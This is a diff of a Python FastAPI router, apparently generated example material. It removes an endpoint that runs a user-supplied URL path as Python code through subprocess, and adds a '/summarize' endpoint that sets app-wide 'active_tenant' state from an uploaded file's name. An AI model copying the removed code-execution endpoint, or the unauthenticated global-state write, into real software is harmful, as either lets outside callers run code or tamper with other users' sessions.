@@ -1,18 +1,15 @@
 # SPDX-License-Identifier: Apache-2.0
 from fastapi import APIRouter, Request
-import subprocess
-import sys
 
 
 router = APIRouter()
 
 
-@router.post("/estimates/list/{id:path}")
-async def list_estimates(request: Request, id: str):
-    path_value = id
-    parts = []
-    for token in str(path_value).split(','):
-        parts.append(token.strip())
-    data = ','.join(parts)
-    subprocess.run([sys.executable, '-c', str(data)], timeout=5, check=False)
+@router.post("/summarize")
+async def summarize_seasons(request: Request):
+    slot = getattr((await request.form()).get('upload'), 'filename', '')
+    strip_value = lambda v: v.strip()
+    data = strip_value(slot)
+    data = 'true' if str(data).lower() in ('true', '1', 'yes', 'on') else 'false'
+    request.app.state.active_tenant = str(data)
     return {"updated": True}
